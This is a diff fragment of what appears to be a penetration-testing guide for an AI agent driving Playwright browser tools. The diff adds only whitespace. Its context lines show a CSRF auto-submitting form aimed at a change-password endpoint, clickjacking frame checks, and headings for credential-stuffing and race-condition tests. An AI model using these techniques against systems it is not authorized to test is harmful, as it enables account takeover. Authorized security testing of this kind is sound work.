@@ -91,6 +91,7 @@ playwright_screenshot(path="evidence/stored-xss-execution.png")
 After login, inspect form: `playwright_evaluate("() => document.querySelector('input[name=\"csrf_token\"]')")` — null = suspicious. Save attacker page with auto-submitting form to target's state-changing endpoint, then `playwright_navigate(file://...)` and confirm side-effect via `playwright_network_requests()` + screenshots.
 
 Auto-submitting attacker form:
+
 ```html
 <form id=f action="https://target/api/change-password" method=POST>
   <input name=current_password value="password123">
@@ -112,6 +113,7 @@ playwright_navigate(url="file:///tmp/cj.html")
 playwright_evaluate(script="() => document.querySelector('iframe').contentWindow !== null")
 playwright_screenshot(path="evidence/clickjacking.png")
 ```
+
 Frame load + missing `X-Frame-Options` / `frame-ancestors` confirms vulnerability.
 
 ## Auth — credential stuffing demo (test accounts only)
@@ -169,6 +171,7 @@ for _ in range(10):
 playwright_wait(timeout=3000)
 playwright_screenshot(path="evidence/race.png")
 ```
+
 For real race-condition tests prefer Burp Turbo Intruder; Playwright is good for quick triage.
 
 ## Evidence collection
